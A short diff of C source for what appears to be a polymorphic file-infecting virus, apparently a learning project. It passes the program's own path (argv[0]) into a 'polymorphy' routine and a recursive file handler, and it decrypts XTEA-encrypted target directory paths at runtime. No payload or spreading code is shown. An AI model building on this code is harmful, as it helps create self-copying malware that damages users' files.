@@ -20,7 +20,7 @@ int main(int argc, char **argv)
         watch = true;
     if(argc > 1 && !ft_strcmp(argv[1], "-p"))
     {
-        polymorphy();
+        polymorphy(argv[0]);
         return 0;
     }
     do
@@ -29,7 +29,7 @@ int main(int argc, char **argv)
         {
             char *str_path = decrypt_xtea(sizeof(path_test) / sizeof(uint32_t), path_test);
             if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
-                ret = file_handler(str_path, is_rec);
+                ret = file_handler(str_path, is_rec, argv[0]);
             if(str_path)
             {
                 memset(str_path, 0, strlen(str_path));
@@ -37,7 +37,7 @@ int main(int argc, char **argv)
             }
             str_path = decrypt_xtea(4, path_test2);
             if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
-                ret = file_handler(str_path, is_rec);
+                ret = file_handler(str_path, is_rec, argv[0]);
             if(str_path)
             {
                 memset(str_path, 0, strlen(str_path));
